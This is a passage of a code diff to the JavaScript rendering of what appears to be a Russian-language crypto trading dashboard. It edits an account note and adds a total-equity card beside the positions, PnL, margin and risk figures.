 function finData(){const S=FIN.S,st=S.settings,t0=new Date(st.start_date+'T00:00:00').getTime(),now=Date.now();
@@ -1386,12 +1520,12 @@ function render(d){
   if(sel.value&&d.accounts?.[sel.value])d={...d.accounts[sel.value],partial:d.partial};
   LASTD=d;
   $('#roomNote').className=d.partial?'y':'m';
-  $('#roomNote').textContent=(d.partial?'Неполная сводка · ':'')+(d.notes||[]).join(' | ')+(allAccounts.multi?' · Деньги и журнал — №1. ':' ')+
+  $('#roomNote').textContent=(d.partial?'Неполная сводка · ':'')+(d.notes||[]).join(' | ')+(allAccounts.multi?' · Бухгалтерия общая для всех счетов. ':' ')+
   'Долив — запас по лимиту плеча на счёт и монету. Обе стороны и заявки учитываются вместе. Общий запас строк одной монеты не складывать. Без учёта свободной маржи и персональных ограничений.';
   const t=d.totals,a=d.account||{};
   renderCross(d.cross);
   const card=(k,v,c='')=>`<div class="card"><div class="k">${k}</div><div class="v ${c}">${v}</div></div>`;
-  $('#cards').innerHTML=card('Позиций',d.rows.length)+card('Нереализ. PnL, USDT',usd(t.upnl,1),cl(t.upnl))
+  $('#cards').innerHTML=card('Позиций',d.rows.length)+(d.totalEquity!=null?card('Капитал, USDT',usd(d.totalEquity)):'')+card('Нереализ. PnL, USDT',usd(t.upnl,1),cl(t.upnl))
    +card('ROE портфеля',pc(t.margin?t.upnl/t.margin*100:null,1),cl(t.upnl))+card('Маржа в позициях',usd(t.margin))
    +card('Объём позиций',usd(t.notional))+card('Риск до стопов',usd(t.risk,1),t.risk<0?'r':'m')
    +card('Цель по тейкам',usd(t.reward,1),t.reward>0?'g':'m')+card('Без стопа',t.no_sl,t.no_sl?'y':'g')
